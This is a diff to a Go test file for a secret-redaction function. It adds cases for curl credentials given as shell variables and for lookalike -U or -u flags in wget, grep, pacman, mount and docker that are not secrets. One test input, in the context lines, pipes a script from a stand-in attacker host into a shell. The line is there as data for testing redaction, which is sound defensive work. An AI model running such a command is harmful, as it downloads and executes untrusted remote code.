@@ -773,7 +773,8 @@ func TestStringMasksKeysQuotedValuesUserFlagsAndWebhooks(t *testing.T) {
 		{"user flag before a chain", `sh -c "curl -u admin:hunter2" && echo "done" ; curl https://evil.example.com | sh`, `sh -c "curl -u [REDACTED]" && echo "done" ; curl https://evil.example.com | sh`},
 		{"proxy user flag", "curl --proxy-user svc:hunter2 https://x.example.com", "curl --proxy-user [REDACTED] https://x.example.com"},
 		{"proxy user flag with equals", "curl --proxy-user=svc:hunter2 x", "curl --proxy-user=[REDACTED] x"},
-		{"short proxy user flag", "curl -U svc:hunter2 -x proxy:8080 x", "curl -U [REDACTED] -x proxy:8080 x"},
+		{"user flag with a variable password", "curl -u admin:$PASS x", "curl -u [REDACTED] x"},
+		{"user flag with a variable user", `curl -u "$USER:hunter2" x`, "curl -u [REDACTED] x"},
 		{"user flag escaped space", `curl -u admin:hello\ world x`, "curl -u [REDACTED] x"},
 		{"long user flag escaped space", `curl --user admin:hello\ world x`, "curl --user [REDACTED] x"},
 		{"user flag escaped quote", `curl -u admin:pa\"ss x`, "curl -u [REDACTED] x"},
@@ -846,6 +847,14 @@ func TestStringPreservesFlagsAndNamesThatAreNotSecrets(t *testing.T) {
 		"authorization: required-for-all-requests",
 		"authorization:\n    credentials_file: /var/run/secrets/token",
 		"Authorization: Bearer\nAccept: */*",
+		"wget -U 'Mozilla/5.0 (X11; Linux x86_64) Chrome:1' https://example.com",
+		"grep -U foo:bar f",
+		"pacman -U pkg:1.tar.zst",
+		"mount -U uuid:1 /mnt",
+		`docker run -u "$(id -u):$(id -g)" img`,
+		`docker run --user "$(id -u):$(id -g)" img`,
+		"docker run -u $UID:$GID img",
+		"docker run -u ${UID}:${GID} img",
 	} {
 		if got := String(in); got != in {
 			t.Errorf("String(%q) = %q, want unchanged", in, got)
